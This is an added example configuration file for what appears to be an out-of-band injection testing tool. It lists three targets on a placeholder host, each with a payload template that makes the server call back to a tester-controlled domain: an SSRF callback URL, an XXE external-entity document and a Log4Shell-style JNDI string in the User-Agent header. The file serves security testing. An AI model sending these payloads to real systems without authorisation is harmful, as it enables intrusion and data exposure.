@@ -1,0 +1,29 @@
+{
+  "_comment": "Copy to oob/targets.json and edit. One entry = one injection point = one request. Keep it small.",
+  "targets": [
+    {
+      "id": "pdf-import-ssrf",
+      "method": "POST",
+      "url": "https://example.citymesh.com/api/import",
+      "location": "json",
+      "field": "url",
+      "template": "{{CALLBACK}}/ssrf"
+    },
+    {
+      "id": "xml-upload-xxe",
+      "method": "POST",
+      "url": "https://example.citymesh.com/api/xml",
+      "location": "body",
+      "content_type": "application/xml",
+      "template": "<?xml version=\"1.0\"?><!DOCTYPE r [<!ENTITY e SYSTEM \"{{CALLBACK}}/xxe\">]><r>&e;</r>"
+    },
+    {
+      "id": "user-agent-jndi",
+      "method": "GET",
+      "url": "https://example.citymesh.com/",
+      "location": "header",
+      "name": "User-Agent",
+      "template": "${jndi:ldap://{{DOMAIN}}/a}"
+    }
+  ]
+}
